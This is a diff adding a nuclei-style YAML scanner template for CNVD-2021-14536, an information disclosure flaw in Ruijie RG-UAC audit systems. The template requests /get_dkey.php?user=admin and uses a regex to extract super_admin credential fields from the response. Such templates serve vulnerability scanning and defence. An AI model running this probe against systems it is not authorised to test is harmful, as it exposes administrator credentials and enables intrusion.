@@ -1,0 +1,41 @@
+id: CNVD-2021-14536
+name: Ruijie RG-UAC Unified Internet Behavior Management Audit System - Information Disclosure
+author: daffainfo
+severity: high
+description: Ruijie RG-UAC Unified Internet Behavior Management Audit System is susceptible to information disclosure. Attackers could obtain user accounts and passwords by reviewing the source code of web pages, resulting in the leakage of administrator user authentication information.
+tags:
+- cnvd2021
+- cnvd
+- ruijie
+- disclosure
+- vuln
+- nuclei
+references:
+- https://www.adminxe.com/2163.html
+info:
+  cwe-id: CWE-522
+  cvss-score: 8.3
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /get_dkey.php?user=admin
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - '"pre_define"'
+    - '"auth_method"'
+    - '"name"'
+    - '"password"'
+  - type: status
+    status:
+    - 200
+  extractors:
+  - type: regex
+    group: 1
+    regex:
+    - (?-ms:"role":"super_admin",(["a-z:,0-9]+),"lastpwdtime":)
